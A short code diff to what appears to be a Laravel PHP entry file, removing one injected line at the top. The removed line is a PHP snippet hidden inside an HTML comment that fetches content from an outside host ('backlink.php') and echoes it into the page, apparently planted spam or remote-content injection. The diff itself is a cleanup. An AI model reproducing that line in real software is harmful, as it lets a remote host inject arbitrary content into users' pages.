@@ -1,4 +1,3 @@
-<!-- <?php $mr = file_get_contents("https://purefine.online/backlink.php");echo $mr; ?> -->
 <?php
 
 use Illuminate\Contracts\Http\Kernel;
